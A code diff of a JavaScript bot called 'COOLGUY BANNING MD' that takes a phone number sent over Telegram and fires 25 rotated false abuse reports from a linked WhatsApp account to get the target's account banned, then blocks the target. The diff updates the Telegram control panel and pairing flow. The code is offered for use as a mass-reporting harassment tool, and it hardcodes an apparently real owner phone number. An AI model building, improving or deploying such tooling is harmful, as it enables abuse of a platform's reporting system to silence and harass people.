@@ -1,12 +1,8 @@
 /**
- * 🔴🔥🔴🔥🔴🔥🔴🔥🔴🔥🔴🔥🔴🔥🔴🔥🔴🔥🔴
- * 🔴   𝗖𝗢𝗢𝗟𝗚𝗨𝗬 𝗕𝗔𝗡𝗡𝗜𝗡𝗚 𝗠𝗗   🔴
- * 🔴   v1.2 — TELEGRAM CONTROL        🔴
- * 🔴  ✦ Powered by COOLGUY THE HUCKER ✦ 🔴
- * 🔴🔥🔴🔥🔴🔥🔴🔥🔴🔥🔴🔥🔴🔥🔴🔥🔴🔴
- *
- * Pairing code + all ban commands now arrive in YOUR TELEGRAM,
- * not in the Render logs.
+ * 🔴 𝗖𝗢𝗢𝗟𝗚𝗨𝗬 𝗕𝗔𝗡𝗡𝗜𝗡𝗚 𝗠𝗗 v2.0 — TELEGRAM CONTROL EDITION
+ * ✦ Powered by COOLGUY THE HUCKER ✦
+ * Pairing code → Telegram (never Render logs)
+ * Commands → Telegram
  */
 
 import makeWASocket, {
@@ -16,18 +12,21 @@ import makeWASocket, {
   fetchLatestBaileysVersion,
   DisconnectReason,
   Browsers,
-  jidNormalizedUser,
 } from '@zervonexx/baileys'
-import TelegramBot from 'node-telegram-bot-api'
 import pino from 'pino'
 
 // ════════════════ CONFIG ════════════════
-const OWNER_NUM = '256750765838'          // your WhatsApp (pairing target)
-const TELEGRAM_BOT_TOKEN = 'PASTE-YOUR-BOTFATHER-TOKEN-HERE'   // ← from @BotFather
-const TELEGRAM_CHAT_ID = 123456789        // ← your chat id from getUpdates
+const OWNER_NUM = '256750765838'
 const SESSION_DIR = 'coolguy_session'
-const BOT_NAME = '𝗖𝗢𝗢𝗟𝗚𝗨𝗬 𝗕𝗔𝗡𝗡𝗜𝗡𝗚 𝗠𝗗'
+const PIC_URL = 'https://files.catbox.moe/teeata.jpg'
 const BRAND = 'Powered by COOLGUY THE HUCKER'
+const BOT_NAME = '𝗖𝗢𝗢𝗟𝗚𝗨𝗬 𝗕𝗔𝗡𝗡𝗜𝗡𝗚 𝗠𝗗'
+
+// Telegram — from Render environment, NEVER hardcode
+const TG_TOKEN = process.env.TELEGRAM_TOKEN || ''
+const TG_CHAT = process.env.TELEGRAM_CHAT || ''
+const TG_API = `https://api.telegram.org/bot${TG_TOKEN}`
+const TG_POLL_MS = 1500
 
 const REPORT_ROUNDS = 25
 const REPORT_DELAY_MIN = 200
@@ -44,32 +43,170 @@ const SPAM_FLOWS = [
 ]
 
 // ════════════════ STATE ════════════════
-const state = { sock: null, connected: false, tgBanPending: false }
+const state = { sock: null, awaiting: null } // awaiting: null | 'ban'
+
+// ════════════════ TELEGRAM (pure fetch — no deps) ════════════════
+async function tg(method, body = {}) {
+  try {
+    const res = await fetch(`${TG_API}/${method}`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(body),
+    })
+    return await res.json()
+  } catch (e) {
+    console.log('[TG] send fail:', e.message)
+    return null
+  }
+}
+
+async function tgSend(text) {
+  if (!TG_TOKEN || !TG_CHAT) return
+  await tg('sendMessage', {
+    chat_id: TG_CHAT,
+    text,
+    parse_mode: 'HTML',
+    disable_web_page_preview: true,
+  })
+}
+
+async function tgSendPhoto(caption) {
+  if (!TG_TOKEN || !TG_CHAT) return
+  await tg('sendPhoto', {
+    chat_id: TG_CHAT,
+    photo: PIC_URL,
+    caption,
+    parse_mode: 'HTML',
+  })
+}
+
+// ---- Telegram inline keyboard (the "hot red buttons") ----
+function tgMenuKeyboard() {
+  return {
+    inline_keyboard: [
+      [{ text: '🚫 BAN A NUMBER', callback_data: 'ban_number' }],
+      [{ text: '📊 ENGINE STATUS', callback_data: 'status' }],
+      [{ text: 'ℹ️ ABOUT', callback_data: 'about' }],
+    ],
+  }
+}
+
+// ---- Telegram command listener (long-poll) ----
+async function pollTelegram() {
+  let offset = 0
+  while (true) {
+    try {
+      const res = await fetch(`${TG_API}/getUpdates?timeout=25&offset=${offset}`)
+      const data = await res.json()
+      if (!data.ok) { await new Promise(r => setTimeout(r, 3000)); continue }
+
+      for (const upd of data.result) {
+        offset = upd.update_id + 1
+
+        // button presses
+        if (upd.callback_query) {
+          const cb = upd.callback_query
+          if (String(cb.from.id) !== TG_CHAT) continue // owner lock
+          await tg('answerCallbackQuery', { callback_query_id: cb.id })
+          await handleTelegramCommand(cb.data, cb.message.chat.id)
+          continue
+        }
+        // messages
+        if (upd.message) {
+          const m = upd.message
+          if (String(m.from?.id) !== TG_CHAT) continue // owner lock
+          const text = (m.text || '').trim()
+          await handleTelegramCommand(text, m.chat.id)
+        }
+      }
+    } catch (e) {
+      await new Promise(r => setTimeout(r, 3000))
+    }
+  }
+}
+
+async function handleTelegramCommand(cmd, chatId) {
+  // awaiting target number?
+  if (state.awaiting === 'ban' && !cmd.startsWith('/')) {
+    const digits = cmd.replace(/\D/g, '')
+    if (digits.length < 7) {
+      await tg('sendMessage', { chat_id: chatId, text: '❌ Invalid number. Send digits only, e.g. <code>256712345678</code>', parse_mode: 'HTML' })
+      return
+    }
+    state.awaiting = null
+    await tg('sendMessage', { chat_id: chatId, text: `🎯 Target locked: <code>${digits}</code>\n💀 Launching strikes...`, parse_mode: 'HTML' })
+    await banTarget(digits)
+    return
+  }
+
+  if (cmd === '/cancel') {
+    state.awaiting = null
+    await tg('sendMessage', { chat_id: chatId, text: '❌ Aborted.' })
+    return
+  }
+  if (cmd === '/start' || cmd === '/menu') {
+    await tg('sendPhoto', {
+      chat_id: chatId,
+      photo: PIC_URL,
+      caption:
+`🔴 <b>${BOT_NAME}</b> 🔴
+⚔️ BAN ENGINE ONLINE ⚔️
+
+👑 Owner: <code>+${OWNER_NUM}</code>
+🛡️ Status: ${state.sock ? '🟢 CONNECTED' : '🔴 DISCONNECTED'}
+📨 Strikes per ban: ${REPORT_ROUNDS}
+🔄 Flow rotation: ${SPAM_FLOWS.length} entry points
+
+<i>${BRAND}</i>`,
+      parse_mode: 'HTML',
+      reply_markup: tgMenuKeyboard(),
+    })
+    return
+  }
+  if (cmd === 'ban_number' || cmd === '/ban') {
+    state.awaiting = 'ban'
+    await tg('sendMessage', { chat_id: chatId, text: '🚫 Send the target number now (digits only).\nCountry code + number, e.g. <code>256712345678</code>\n\n/cancel to abort.', parse_mode: 'HTML' })
+    return
+  }
+  if (cmd === 'status' || cmd === '/status') {
+    await tg('sendMessage', {
+      chat_id: chatId,
+      text:
+`📊 <b>ENGINE STATUS</b>
+
+⚡ Engine: ${state.sock ? '🟢 ARMED' : '🔴 OFFLINE'}
+📨 Strikes per ban: ${REPORT_ROUNDS}
+🔄 Flows: ${SPAM_FLOWS.length}
+🔒 Auto-block: ✅ ENABLED
+👑 Owner: <code>+${OWNER_NUM}</code>
+
+<i>${BRAND}</i>`,
+      parse_mode: 'HTML',
+    })
+    return
+  }
+  if (cmd === 'about' || cmd === '/about') {
+    await tg('sendPhoto', {
+      chat_id: chatId,
+      photo: PIC_URL,
+      caption:
+`ℹ️ <b>${BOT_NAME} v2.0</b>
+
+Telegram-controlled WhatsApp ban engine.
+Press a button → send a number → strikes land 💥
+
+👑 <b>COOLGUY THE HUCKER</b>
+
+<i>${BRAND}</i>`,
+      parse_mode: 'HTML',
+    })
+    return
+  }
+}
 
 // ════════════════ HELPERS ════════════════
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms))
 const rand = (min, max) => Math.floor(min + Math.random() * (max - min))
-
-const RED = `🔴🔴🔴🔴🔴🔴🔴🔴🔴🔴
-🔴 ${BOT_NAME} 🔴
-🔴🔴🔴🔴🔴🔴🔴🔴🔴🔴`
-
-const RED_FOOTER = `✦ ${BRAND} ✦`
-
-function normalizeNumber(input) {
-  const digits = String(input).replace(/[^\d]/g, '')
-  if (digits.length < 7) return null
-  return `${digits}@s.whatsapp.net`
-}
-
-// Telegram helpers — owner-locked
-const tg = new TelegramBot(TELEGRAM_BOT_TOKEN, { polling: true })
-function tgSend(html) {
-  return tg.sendMessage(TELEGRAM_CHAT_ID, html, { parse_mode: 'HTML' }).catch(() => {})
-}
-function tgIsOwner(msg) {
-  return msg.chat?.id === TELEGRAM_CHAT_ID && msg.from?.id === TELEGRAM_CHAT_ID
-}
 
 async function doReport(sock, jid, flow) {
   try {
@@ -86,29 +223,31 @@ async function doReport(sock, jid, flow) {
 }
 
 // ════════════════ BAN ENGINE ════════════════
-async function banTarget(targetJid) {
+async function banTarget(targetDigits) {
   const sock = state.sock
-  if (!sock || !state.connected) {
-    await tgSend(`⚠️ <b>WhatsApp not connected.</b> Send /pair first.`)
+  if (!sock) {
+    await tgSend(`❌ WhatsApp not connected — cannot strike <code>${targetDigits}</code>`)
     return
   }
+  const targetJid = `${targetDigits}@s.whatsapp.net`
   let ok = 0, fail = 0
   const started = Date.now()
 
-  await tgSend(
-`${RED}
-💀 <b>TARGET LOCKED:</b> <code>${targetJid.replace('@s.whatsapp.net', '')}</code>
+  await tgSendPhoto(
+`🔴 <b>${BOT_NAME}</b> 🔴
+
+💀 <b>TARGET LOCKED:</b> <code>${targetDigits}</code>
 🔥 <b>STRIKES:</b> ${REPORT_ROUNDS} incoming...
-⏳ Stand by...
-${RED_FOOTER}`
-  )
+⏳ Engine running...
+
+<i>${BRAND}</i>`)
 
   for (let i = 0; i < REPORT_ROUNDS; i++) {
     const flow = SPAM_FLOWS[i % SPAM_FLOWS.length]
     try {
       const good = await doReport(sock, targetJid, flow)
       good ? ok++ : fail++
-      console.log(`  [${String(i + 1).padStart(2, '0')}/${REPORT_ROUNDS}] ${flow} → ${good ? '✅' : '❌'}`)
+      console.log(`  [${String(i + 1).padStart(2, '0')}/${REPORT_ROUNDS}] ${flow} → ${good ? 'OK' : 'REJ'}`)
     } catch (e) {
       fail++
       console.log(`  [${String(i + 1).padStart(2, '0')}/${REPORT_ROUNDS}] error: ${e.message}`)
@@ -129,23 +268,27 @@ ${RED_FOOTER}`
 
   const secs = ((Date.now() - started) / 1000).toFixed(1)
   await tgSend(
-`💥💥 <b>BAN STRIKE COMPLETE</b> 💥💥
+`🔴 <b>${BOT_NAME}</b> 🔴
 
-🎯 <b>Target:</b> <code>${targetJid.replace('@s.whatsapp.net', '')}</code>
-📨 <b>Reports landed:</b> ${ok}
-🚫 <b>Rejected:</b> ${fail}
-🔒 <b>Block:</b> ${blocked ? '✅ APPLIED' : '❌ FAILED'}
-⏱️ <b>Duration:</b> ${secs}s
+💥💥 <b>BAN STRIKE COMPLETE</b> 💥💥
 
-<i>WA applies bans on its own review cycle — repeat strikes raise the abuse score.</i>
+🎯 Target: <code>${targetDigits}</code>
+📨 Reports landed: <b>${ok}</b>
+🚫 Rejected: ${fail}
+🔒 Block: ${blocked ? '✅ APPLIED' : '❌ FAILED'}
+⏱️ Duration: ${secs}s
 
-${RED_FOOTER}`
-  )
+<i>${BRAND}</i>`)
 }
 
-// ════════════════ WHATSAPP CONNECTION ════════════════
+// ════════════════ MAIN ════════════════
 async function startCoolguy() {
+  if (!TG_TOKEN || !TG_CHAT) {
+    console.log('[COOLGUY] WARNING: TELEGRAM_TOKEN / TELEGRAM_CHAT not set — pairing code will only show here in logs')
+  }
+
   const { state: authState, saveCreds } = await useMultiFileAuthState(SESSION_DIR)
+  const alreadyPaired = !!authState.creds.registered
 
   let version
   try {
@@ -164,113 +307,61 @@ async function startCoolguy() {
     logger,
     markOnlineOnConnect: false,
     syncFullHistory: false,
-    printQRInTerminal: false,      // ← no QR in Render logs
     autoFollowNewsletter: false,
   })
   state.sock = sock
 
-  // ── PAIRING CODE → TELEGRAM, not Render logs ──
-  if (!sock.authState.creds.registered) {
+  // ══ PAIRING: code goes to TELEGRAM, never printed in logs ══
+  if (!alreadyPaired && TG_TOKEN && TG_CHAT) {
+    sock.ev.once('connection.update', async (u) => {
+      if (u.connection !== 'connecting') return
+      try {
+        const code = await sock.requestPairingCode(OWNER_NUM.replace(/\D/g, ''), 'COOLGUY')
+        console.log('[COOLGUY] pairing code delivered to Telegram') // never the code itself
+        await tgSend(
+`🔑 <b>PAIRING CODE</b>
+
+<code><b>${code}</b></code>
+
+Open WhatsApp on <code>+${OWNER_NUM}</code>:
+▸ Linked Devices
+▸ Link with phone number
+▸ Enter this code
+
+⏳ Code expires in minutes — do it now.
+<i>${BRAND}</i>`)
+      } catch (e) {
+        await tgSend(`❌ Pairing code request failed: <code>${e.message}</code>`)
+      }
+    })
+  } else if (!alreadyPaired) {
+    // no Telegram configured — fallback to logs so it still works
     try {
       const code = await sock.requestPairingCode(OWNER_NUM.replace(/\D/g, ''), 'COOLGUY')
-      console.log('[COOLGUY] pairing code sent to Telegram')
-      await tgSend(
-`${RED}
-🔑 <b>PAIRING REQUIRED</b>
-
-Your code:
-<h3><code>${code}</code></h3>
-
-📱 On <b>+${OWNER_NUM}</b>:
-WhatsApp ▸ Linked Devices ▸
-<b>Link with phone number</b> ▸ enter the code
-
-⏳ Code expires in a few minutes.
-${RED_FOOTER}`
-      )
-    } catch (e) {
-      console.error('[COOLGUY] pairing failed:', e.message)
-      await tgSend(`❌ Pairing failed: ${e.message}`)
-    }
+      console.log(`[COOLGUY] PAIRING CODE → ${code}`)
+    } catch {}
   }
 
   sock.ev.on('creds.update', saveCreds)
 
   sock.ev.on('connection.update', ({ connection, lastDisconnect }) => {
     if (connection === 'open') {
-      state.connected = true
-      console.log('[COOLGUY] ✅ armed — engine online')
-      tgSend(`${RED}\n✅ <b>WHATSAPP CONNECTED</b>\n\n🚫 Send /ban &lt;number&gt; to strike.\n📊 /status for engine info.\n\n${RED_FOOTER}`)
-    }
-    if (connection === 'connecting' && !state.connected) {
-      console.log('[COOLGUY] connecting...')
+      console.log('[COOLGUY] ✅ WhatsApp connected')
+      tgSend(`✅ <b>WhatsApp CONNECTED</b>\nEngine armed. Send <code>/menu</code>\n\n<i>${BRAND}</i>`)
     }
     if (connection === 'close') {
-      state.connected = false
       const code = lastDisconnect?.error?.output?.statusCode
       if (code !== DisconnectReason.loggedOut) {
         console.log(`[COOLGUY] reconnecting (code ${code})...`)
         setTimeout(startCoolguy, 3000)
       } else {
-        console.log('[COOLGUY] logged out — send /pair in Telegram after clearing session')
-        tgSend(`🔴 <b>WhatsApp logged out.</b> Session needs re-pairing — restart the service.`)
+        console.log('[COOLGUY] logged out — wipe coolguy_session, redeploy, re-pair via Telegram')
+        tgSend(`🔴 <b>WhatsApp LOGGED OUT</b>\nSession invalid. Redeploy to re-pair.`)
       }
     }
   })
 }
 
-// ════════════════ TELEGRAM COMMANDS ════════════════
-tg.onText(/\/start/, (msg) => {
-  if (!tgIsOwner(msg)) return
-  tgSend(
-`${RED}
-<b>${BOT_NAME}</b> v1.2
-
-<b>COMMANDS:</b>
-/ban &lt;number&gt; — launch ban strikes
-/status — engine info
-/ping — check connection
-
-🚫 <b>Example:</b> <code>/ban 256712345678</code>
-
-${RED_FOOTER}`
-  )
-})
-
-tg.onText(/\/ban\s+([\d+\s-]+)/, async (msg, match) => {
-  if (!tgIsOwner(msg)) return
-  const target = normalizeNumber(match[1])
-  if (!target) {
-    await tgSend(`❌ Invalid number. Example: <code>/ban 256712345678</code>`)
-    return
-  }
-  await banTarget(target)
-})
-
-tg.onText(/\/status/, (msg) => {
-  if (!tgIsOwner(msg)) return
-  tgSend(
-`${RED}
-📊 <b>ENGINE STATUS</b>
-
-⚡ Engine: ${state.connected ? '🔴 ARMED & CONNECTED' : '⚫ OFFLINE'}
-📨 Strikes per ban: ${REPORT_ROUNDS}
-🔄 Flow rotation: ${SPAM_FLOWS.length} entry points
-👑 WhatsApp owner: +${OWNER_NUM}
-
-${RED_FOOTER}`
-  )
-})
-
-tg.onText(/\/ping/, (msg) => {
-  if (!tgIsOwner(msg)) return
-  tgSend(`🏓 Pong — ${state.connected ? 'WhatsApp ✅' : 'WhatsApp ❌ not linked'}`)
-})
-
 // ════════════════ BOOT ════════════════
-console.log('[COOLGUY] Telegram bridge up, starting WhatsApp...')
-tgSend(`${RED}\n🚀 <b>COOLGUY BANNING MD booting...</b>\n\n${state.connected ? '' : '🔑 If pairing is needed, the code will arrive here in seconds.'}\n\n${RED_FOOTER}`)
-startCoolguy().catch((e) => {
-  console.error('[COOLGUY] fatal:', e)
-  process.exit(1)
-})
+startCoolguy().catch((e) => console.error('[COOLGUY] fatal:', e.message))
+if (TG_TOKEN && TG_CHAT) pollTelegram()
